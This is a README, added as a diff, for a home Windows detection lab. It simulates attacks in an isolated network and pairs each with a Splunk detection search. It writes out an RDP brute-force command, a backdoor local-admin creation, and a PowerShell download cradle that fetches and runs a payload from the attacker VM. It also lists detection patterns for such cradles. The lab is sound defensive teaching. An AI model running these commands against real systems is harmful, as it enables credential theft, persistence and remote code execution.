@@ -1,1 +1,79 @@
 # Windows-detection-lab
+
+
+A small home lab built to simulate common attacker behavior on a Windows endpoint and detect it using Sysmon + Windows Event Logs forwarded to Splunk.
+
+This is a companion project to my [home SOC lab](#) (Kali/Splunk vs Metasploitable2) and [PCAP incident investigation](#) — built to show detection engineering specifically on a Windows host.
+
+## Architecture
+
+- **Windows 11 VM** (`DESKTOP-P8DB5KJ`) — target machine, Sysmon installed (SwiftOnSecurity config), Splunk Universal Forwarder shipping Windows Security logs + Sysmon logs
+- **Kali Linux VM** — attacker machine, running Splunk Enterprise (receives logs on :9997) and the actual attack tooling
+- Both VMs on a **Host-only** VMware network, isolated from the internet
+- Windows IP: `192.168.127.133` · Kali IP: `192.168.127.50`
+
+![Windows IP config](screenshots/01-windows-ipconfig.png)
+![Kali IP config](screenshots/02-kali-ip.png)
+![Windows logs + Sysmon arriving in Splunk](screenshots/04-splunk-receiving-logs.png)
+
+## Attacks Simulated
+
+### 1. Password Brute Force (RDP)
+Simulated a credential-stuffing attack against RDP using a small password list, with the real password included as the final entry.
+
+```
+nxc rdp 192.168.127.133 -u kashish -p /home/kashish/passlist.txt
+```
+
+**Detection** — flags any source IP with 5+ failed logons (EventCode 4625) in a 5-minute window, without relying on a specific username, since a real attacker won't use yours:
+
+```spl
+index=* sourcetype=WinEventLog:Security EventCode=4625
+| bin _time span=5m
+| stats count as failures by _time, Source_Network_Address
+| where failures >= 5
+```
+
+![Brute force detection](screenshots/06-attack1-bruteforce-detection.png)
+
+**Note:** Hydra's RDP module failed to complete the handshake against this Windows 11 build regardless of settings (NLA on or off). NetExec (`nxc`) handled it cleanly — worth knowing that not every tool plays well with a modern RDP stack, and a failed tool isn't the same as a hardened target.
+
+### 2. Malicious Local Admin Account (Persistence)
+Simulated an attacker who already has access creating a backdoor admin account for later re-entry:
+
+```
+net user backdoor P@ssw0rd123! /add
+net localgroup administrators backdoor /add
+```
+
+**Detection** — any account added to the local Administrators group is rare and sensitive enough to alert on every time, no threshold needed:
+
+```spl
+index=* sourcetype=WinEventLog:Security EventCode=4732 Group_Name=Administrators
+| table _time Account_Name Group_Name
+```
+
+![Admin group addition detection](screenshots/07-attack2-admin-added-detection.png)
+
+### 3. PowerShell Download Cradle
+Simulated a fileless malware delivery pattern — PowerShell pulling and executing a remote script directly in memory:
+
+```
+powershell -c "IEX(New-Object Net.WebClient).DownloadString('http://192.168.127.50:8080/payload.ps1')"
+```
+
+**Detection** — catches the common building blocks of a download cradle (not just one exact phrase), since an attacker can reword the command:
+
+```spl
+index=* source="WinEventLog:Microsoft-Windows-Sysmon/Operational" EventCode=1
+(CommandLine="*DownloadString*" OR CommandLine="*IEX*" OR CommandLine="*Invoke-Expression*" OR CommandLine="*WebClient*")
+| table _time CommandLine ParentImage
+```
+
+![PowerShell download cradle detection](screenshots/08-attack3-powershell-download-detection.png)
+
+## Tools Used
+Windows 11, Sysmon (SwiftOnSecurity config), Splunk Enterprise & Universal Forwarder, Kali Linux, NetExec, Hydra, Python http.server
+
+## Key Takeaway
+Detection logic matters more than the exploitation tool. Two different brute-force tools hit the same target with very different results — the detection search didn't care which one worked, because it was written around the *effect* (failed logons from one source) rather than a specific attack signature.
